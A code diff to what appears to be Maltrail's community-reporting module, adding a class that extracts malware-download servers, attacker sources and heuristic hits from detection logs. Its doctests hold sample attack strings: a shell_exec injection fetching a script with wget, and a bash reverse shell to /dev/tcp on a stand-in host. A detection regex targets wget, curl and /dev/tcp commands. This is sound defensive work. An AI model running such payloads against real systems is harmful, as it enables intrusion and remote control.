@@ -9,13 +9,15 @@ were hit the day before and what it runs on, and is told how many other networks
 are known false alarms: those are not alerted on any more, and the dashboard says so.
 
 What may leave is decided in one place, report(): a trail goes in only when the list of trails has it from
-Maltrail's own public trails or from a public feed (PUBLIC). Own trails, names found by heuristics, local
-addresses, sensors and times of day are never in it. The dashboard and 'maltrail community' show the very
-same report that is sent.
+Maltrail's own public trails or from a public feed (PUBLIC). What is not on a list but looks bad goes in through
+Finds, unless ENABLE_COMMUNITY_FINDS is off. Own trails, local addresses, sensors and times of day are never in it.
+The dashboard and 'maltrail community' show the very same report that is sent.
 """
 
+import collections
 import csv
 import gzip
+import ipaddress
 import json
 import os
 import platform
@@ -24,11 +26,13 @@ import sys
 import threading
 import time
 import traceback
+import urllib.parse
 
 from core import channels
 from core import common
 from core import detection
 from core import log
+from core import release
 from core import triage
 from core import verdict
 from core.alert import parse_event_line
@@ -49,6 +53,8 @@ SPREAD = 6 * 3600           # the reports of a day arrive over this many hours a
 MAX_TRAILS = 5000           # per report, the busiest first. These three are what community/server.py takes
 MAX_TRAIL = 512
 MAX_REPORT = 1500000
+MAX_NAME = 200
+MAX_NAMES = 10              # of one trail, the busiest
 LEAVE_PERIOD = 7 * 86400    # for so long it is tried to tell the server that this one has left
 FALSE_ALARMS_PERIOD = 1800  # how often they are asked for
 MAX_FALSE_ALARMS = 5000     # of a longer list the first ones
@@ -68,6 +74,108 @@ _lock = threading.Lock()        # the state file
 _failed = {"at": 0, "why": None}
 _asked = {"at": 0}              # for false alarms
 _wake = threading.Event()
+
+
+# An attack that carries a command says where the malware is fetched from: "wget http:/5.6.7.8:43963/x.sh" (the log has one slash)
+_FETCHED_RE = re.compile(r"\b(?:wget|curl|fetch|tftp|ftpget|lwp-download)\s[^;|&]{0,200}?(?:(?:https?|t?ftp):/{1,2}|\s)([\w-]{1,63}(?:\.[\w-]{1,63}){1,8}(?::\d{1,5})?)(?=[/\s'\"|;&)]|\Z)|/dev/tcp/(\d{1,3}(?:\.\d{1,3}){3})/(\d{1,5})", re.I)
+_ATTACK_RE = re.compile(r"potential (?:remote code execution|directory traversal|web scanning|[\w ]+ injection)|config file access")
+_SENT_HEURISTICS = {"potential periodic beaconing": "beacon", "potential iot-malware download": "download", "direct .exe download": "download", "direct .dll download": "download", "direct .scr download": "download", "no such domain": "generated", "long domain": "generated"}
+_INTERNAL_RE = re.compile(r"\.(?:local|lan|corp|home|internal|intranet|private|localdomain|arpa|test|invalid|localhost)\Z")
+
+
+def fetched_from(trail):
+    """The servers an attack fetches its malware from
+
+    >>> sorted(fetched_from("192.168.0.2(/index.php?x=shell_exec&y='wget%20http:/5.6.7.8:43963/x.sh%20-o%20/tmp/k;%20chmod') (HTTP 400)"))
+    ['5.6.7.8:43963']
+    >>> sorted(fetched_from("(/x?a=busybox+wget+-q+http:/net.evil.cc/a||bash -i >& /dev/tcp/5.6.7.9/4444)")), sorted(fetched_from("curl/8.1 (+http:/help.example)")), sorted(fetched_from("wget http://10.0.0.1/a"))
+    (['5.6.7.9:4444', 'net.evil.cc'], [], [])
+    """
+
+    text = trail.replace("+", " ")
+    for _ in range(2):          # wget%2520http
+        text = urllib.parse.unquote(text)
+    found = set(match.group(1) or "%s:%s" % match.group(2, 3) for match in _FETCHED_RE.finditer(text))
+    return set(_.lower() for _ in found if _is_outside(_))
+
+
+def _is_outside(host):
+    """A public address or name, with or without a port"""
+
+    host = host.rpartition(":")[0] or host if host.count(":") == 1 else host
+    try:
+        return ipaddress.ip_address(host).is_global and not common.cdn_ip(host)
+    except ValueError:
+        return bool(re.match(r"(?=.{4,200}\Z)(?:[\w-]{1,63}\.)+[a-z][a-z-]{1,62}\Z", host, re.I)) and not _INTERNAL_RE.search(host.lower())
+
+
+def whole(trail, norm):
+    """What was really contacted, None when the trail of the list says it all
+
+    >>> whole("(mirror.waft).cc (HTTP 200)", "cc"), whole("evil.example (NXDOMAIN)", "evil.example"), whole("(*).cc", "cc")
+    ('mirror.waft.cc', None, None)
+    >>> whole("1.2.3.4:443 (connected, asked for pubsub.plex.tv)", "1.2.3.4:443"), whole("evil.example(/a?user=me)", "evil.example")
+    ('pubsub.plex.tv', 'evil.example/a')
+    """
+
+    asked = verdict._ASKED_RE.search(trail)
+    name = (asked.group(1) if asked else verdict.full_name(trail)).partition("?")[0]        # what follows may be a password
+    return name if name and name != norm and "*" not in name and " " not in name and len(name) <= MAX_NAME else None
+
+
+class Finds(object):
+    """What is NOT on the list, or not as such: the names under .cc, the servers attackers fetch their malware from, who tries
+    to break in, and what heuristics noticed of traffic to the outside. One network cannot tell what is new malware. Many can."""
+
+    def __init__(self):
+        self.found = {}             # (how, what) -> entry
+        self.infected = {}          # device -> malware it contacted
+
+    def note(self, how, what, line, info="", trail="", device=None, source=None):
+        if (how, what) not in self.found and len(self.found) >= MAX_FOLLOWED:
+            return
+        entry = self.found.setdefault((how, what), {"events": 0, "infos": set(), "trail": trail, "devices": set(), "sources": set()})
+        entry["events"] += events_in(line)
+        for name, value in (("infos", info), ("devices", device), ("sources", source)):
+            if value and len(entry[name]) < MAX_DEVICES:
+                entry[name].add(value)
+
+    def add(self, event, threat, line):
+        info, outside, listed = event["info"], verdict.from_outside(threat), "heuristic" not in event["reference"]
+        if outside:                 # the trail has the name of this network in it, so it is not sent
+            for server in fetched_from(event["trail"]):
+                self.note("server", server, line, source=threat.src)
+            if not listed and _ATTACK_RE.search(info) and _is_outside(threat.src):
+                self.note("attack", threat.src, line, info)
+        elif listed:
+            name = whole(event["trail"], threat.norm)
+            if name:
+                self.note("name", name, line, info, threat.norm, threat.src)
+            if info.endswith("(malware)") and len(self.infected) < MAX_DEVICES and not verdict._is_resolver(threat):
+                self.infected.setdefault(threat.src, set()).add(threat.norm)
+        else:
+            how = next((_SENT_HEURISTICS[_] for _ in _SENT_HEURISTICS if _ in info), None)
+            if how:
+                note = re.search(r":\d+ \(([\w.-]+\.[a-z][\w-]+)\)", event["trail"])        # 1.2.3.4:443 (www.example.com)
+                what = note.group(1) if note else re.split(r"[ /(]", verdict.full_name(event["trail"]))[0]
+                if _is_outside(what) and "*" not in what:
+                    self.note(how, what.lower(), line, info, device=threat.src)
+
+    def sent(self, public):
+        """The busiest of each kind"""
+
+        retval, per_trail = [], collections.Counter()
+        for how, most in (("server", 100), ("name", 200), ("beacon", 50), ("download", 50), ("generated", 100), ("attack", 300)):
+            for (kind, what), entry in sorted((_ for _ in self.found.items() if _[0][0] == how), key=lambda _: (-len(_[1]["sources"]), -_[1]["events"], _[0])):
+                trail = entry["trail"]
+                if not most or trail and (trail not in public or per_trail[trail] >= MAX_NAMES):
+                    continue
+                most -= 1
+                per_trail[trail] += bool(trail)
+                # what else was on the devices that contacted it: next to known malware it is no coincidence
+                beside = sorted(set(_ for device in entry["devices"] for _ in self.infected.get(device, ()) if _ in public and _ != trail))[:3]
+                retval.append({"how": kind, "what": what, "trail": trail, "info": ", ".join(sorted(entry["infos"])[:3])[:120], "events": entry["events"], "devices": len(entry["devices"]), "sources": len(entry["sources"]), "beside": beside})
+        return retval
 
 
 def _path():
@@ -157,12 +265,16 @@ def setup():
 def report(date):
     """What is sent about one day, without the id that goes with it."""
 
-    day, found, marked = verdict.Day(), {}, triage.false_positives()
+    day, found, marked, finds = verdict.Day(), {}, triage.false_positives(), Finds() if config.ENABLE_COMMUNITY_FINDS is not False else None
     try:
         with open(os.path.join(config.LOG_DIR, "%s.log" % date), "rb") as f:
             for line in f:
                 event = parse_event_line(line.decode(UNICODE_ENCODING, "replace"))
-                threat = day.add(event) if event and detection.NAME not in event["trail"] and "heuristic" not in event["reference"] and "custom" not in event["reference"] else None
+                threat = day.add(event) if event and detection.NAME not in event["trail"] and "custom" not in event["reference"] else None
+                if threat is not None and finds:
+                    finds.add(event, threat, line)
+                if "heuristic" in (event or {}).get("reference", ""):
+                    continue
                 if threat is None or threat.norm not in found and len(found) >= MAX_FOLLOWED:
                     continue
                 entry = found.setdefault(threat.norm, {"type": threat.type, "events": 0, "devices": set(), "threats": {}, "false_alarm": False})
@@ -188,7 +300,7 @@ def report(date):
         trails.append({"trail": trail, "type": entry["type"], "list": public[trail], "events": entry["events"], "devices": len(entry["devices"]),
                        "inbound": all(verdict.from_outside(_) for _ in threats),
                        "connected": True if True in landed else None if None in landed else False, "false_alarm": entry["false_alarm"]})
-    return {"version": VERSION, "date": date, "setup": setup(), "trails": trails}
+    return {"version": release.current(), "date": date, "setup": setup(), "trails": trails, "finds": finds and finds.sent(public)}
 
 
 def yesterday(now=None):
